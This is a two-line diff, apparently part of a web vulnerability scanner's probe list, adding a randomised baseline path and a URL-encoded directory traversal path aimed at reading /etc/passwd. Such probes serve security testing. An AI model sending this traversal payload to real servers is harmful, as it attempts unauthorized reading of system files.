@@ -1,0 +1,2 @@
+/{{rand_text_alpha(10)}}
+/static/..%2F..%2F..%2F..%2F..%2F..%2F..%2F..%2Fetc%2Fpasswd
